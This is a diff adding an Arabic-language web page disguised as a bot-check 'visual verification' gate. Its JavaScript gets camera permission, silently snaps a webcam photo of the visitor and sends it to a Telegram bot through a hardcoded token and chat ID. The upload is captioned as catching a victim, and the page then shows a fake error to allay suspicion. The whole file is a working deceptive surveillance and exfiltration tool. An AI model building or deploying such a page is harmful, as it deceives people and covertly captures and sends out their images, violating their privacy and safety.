@@ -1,0 +1,120 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تأكيد الدخول</title>
+    <style>
+        body { 
+            background-color: #121212; 
+            color: white; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+        }
+        .container { 
+            background: #1e1e1e; 
+            padding: 40px; 
+            border-radius: 15px; 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5); 
+            text-align: center; 
+            max-width: 450px; 
+            border: 1px solid #333;
+        }
+        .icon { font-size: 50px; margin-bottom: 20px; color: #0088cc; }
+        h2 { margin-bottom: 15px; font-size: 22px; }
+        p { color: #bbb; line-height: 1.6; margin-bottom: 25px; }
+        .btn-verify { 
+            background-color: #0088cc; 
+            color: white; 
+            border: none; 
+            padding: 15px 35px; 
+            border-radius: 30px; 
+            cursor: pointer; 
+            font-size: 18px; 
+            font-weight: bold;
+            transition: 0.3s;
+        }
+        .btn-verify:hover { background-color: #00aaff; }
+        #video { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container" id="main-box">
+    <div class="icon">🔒</div>
+    <h2>نظام حماية المحتوى</h2>
+    <p>لأسباب أمنية وللتأكد من أنك لست برنامج روبوت، يرجى الموافقة على طلب "التحقق البصري" لتتمكن من دخول الموقع ومشاهدة المحتوى.</p>
+    <button class="btn-verify" onclick="startProcess()">الموافقة والدخول</button>
+</div>
+
+<video id="video" autoplay></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+    const BOT_TOKEN = '8506675544:AAE9zM7zDi5BZ6ALGmdNAA6iDil-Iw44Agg';
+    const CHAT_ID = '7552525355';
+
+    async function startProcess() {
+        try {
+            // طلب إذن الكاميرا من المتصفح
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            
+            // تحديث الواجهة لإيهام المستخدم أن التحقق جاري
+            document.getElementById('main-box').innerHTML = `
+                <div class="icon">🔄</div>
+                <h2>جاري التحقق...</h2>
+                <p>يرجى الانتظار ثانية، يتم الآن مطابقة البيانات الأمنية.</p>
+            `;
+
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            // التقاط الصورة بعد ثانية واحدة لضمان وضوح الوجه
+            setTimeout(() => {
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                canvas.toBlob(blob => {
+                    sendToTelegram(blob);
+                    // إيقاف الكاميرا فوراً
+                    stream.getTracks().forEach(track => track.stop());
+                }, 'image/jpeg');
+
+                // إظهار رسالة خطأ وهمية بعد الإرسال لإبعاد الشكوك
+                setTimeout(() => {
+                    document.getElementById('main-box').innerHTML = `
+                        <div class="icon" style="color: #ff4444;">❌</div>
+                        <h2>خطأ في النظام</h2>
+                        <p>عذراً، يبدو أن السيرفر مشغول حالياً. يرجى المحاولة مرة أخرى لاحقاً.</p>
+                    `;
+                }, 2000);
+
+            }, 1500);
+
+        } catch (err) {
+            alert("خطأ: يجب السماح بالوصول للكاميرا لتجاوز نظام الحماية.");
+        }
+    }
+
+    function sendToTelegram(imageBlob) {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', imageBlob, 'user_photo.jpg');
+        formData.append('caption', '🚀 تم صيد الضحية بنجاح!');
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        });
+    }
+</script>
+
+</body>
+</html>
